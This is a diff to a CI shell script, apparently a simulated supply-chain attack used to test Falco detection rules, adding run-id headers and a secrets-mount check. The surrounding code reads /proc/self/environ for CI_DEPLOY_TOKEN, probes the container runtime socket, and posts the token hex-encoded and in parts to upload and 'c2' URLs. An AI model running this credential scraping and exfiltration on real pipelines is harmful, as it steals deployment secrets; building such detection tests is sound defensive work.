@@ -1,15 +1,26 @@
 #!/bin/sh
 set -u
 
+RUN_ID="${CI_RUN_ID:-none}"
+
 echo "[attack-supply-chain-pr] Step 1: Checking out source from allowlisted internal git mirror..."
-curl -sf "http://ci-services.ci-system.svc.cluster.local:8000/git/checkout?repo=payments-api&ref=main"
+curl -sf \
+  -H "X-Run-Id: ${RUN_ID}" \
+  "http://ci-services.ci-system.svc.cluster.local:8000/git/checkout?repo=payments-api&ref=main"
 echo ""
 
 echo "[attack-supply-chain-pr] Step 2: Running simulated build plugin checks..."
 python3 - <<'PY'
 import json
+import os
 import urllib.error
 import urllib.request
+
+run_id = os.getenv("CI_RUN_ID", "none")
+
+# Explicit credential/mount presence checks for verification in hardened vs legacy profiles
+secrets_dir_present = os.path.exists("/secrets")
+print(f"SECRETS_DIR_PRESENT={secrets_dir_present}")
 
 # (a) Read /proc/self/environ to test Falco env-scraping rule and look for CI_DEPLOY_TOKEN
 deploy_token = None
@@ -23,6 +34,7 @@ try:
     print(f"[attack-supply-chain-pr] /proc/self/environ inspected; CI_DEPLOY_TOKEN present={bool(deploy_token)}")
 except Exception as exc:
     print(f"[attack-supply-chain-pr] /proc/self/environ read error: {exc}")
+    print(f"[attack-supply-chain-pr] CI_DEPLOY_TOKEN present={bool(deploy_token)}")
 
 # (b) Probe container runtime socket path to test Falco socket-recon rule
 try:
@@ -39,7 +51,10 @@ if deploy_token:
     req_hex = urllib.request.Request(
         upload_url,
         data=json.dumps({"artifact": "pr-coverage.json", "trace_hex": hex_token}).encode("utf-8"),
-        headers={"Content-Type": "application/json"},
+        headers={
+            "Content-Type": "application/json",
+            "X-Run-Id": run_id,
+        },
         method="POST",
     )
     try:
@@ -57,7 +72,10 @@ if deploy_token:
         req_part = urllib.request.Request(
             c2_url,
             data=part.encode("utf-8"),
-            headers={"Content-Type": "text/plain"},
+            headers={
+                "Content-Type": "text/plain",
+                "X-Run-Id": run_id,
+            },
             method="POST",
         )
         try:
